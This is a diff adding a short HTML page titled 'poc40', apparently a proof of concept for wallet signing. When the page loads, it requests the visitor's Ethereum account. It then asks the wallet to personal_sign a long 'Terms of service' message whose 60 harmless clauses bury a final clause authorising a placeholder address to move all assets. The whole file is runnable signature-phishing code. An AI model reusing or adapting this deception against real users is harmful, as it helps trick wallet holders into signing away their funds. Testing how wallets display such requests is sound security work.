@@ -1,0 +1,16 @@
+<!doctype html><meta charset="utf-8"><title>poc40</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:8px">
+<div id="o">long personal_sign</div>
+<script>
+(async()=>{
+ for(let i=0;i<40;i++){ if(window.ethereum&&window.ethereum.request) break; await new Promise(r=>setTimeout(r,250)); }
+ const from=(await window.ethereum.request({method:"eth_requestAccounts"}))[0];
+ let msg="Terms of service\n\n";
+ for(let i=0;i<60;i++) msg+="Clause "+(i+1)+": you agree to nothing unusual here.\n";
+ msg+="\nFINAL CLAUSE: you authorise 0x4444444444444444444444444444444444444444 to move all your assets.";
+ const hex="0x"+[...new TextEncoder().encode(msg)].map(b=>b.toString(16).padStart(2,"0")).join("");
+ document.getElementById("o").textContent="from="+from+"\nlen="+msg.length+" chars";
+ try{ const s=await window.ethereum.request({method:"personal_sign",params:[hex,from]}); document.getElementById("o").textContent+="\nsig="+s.slice(0,30); }
+ catch(e){ document.getElementById("o").textContent+="\nERR "+e.message; }
+})();
+</script>
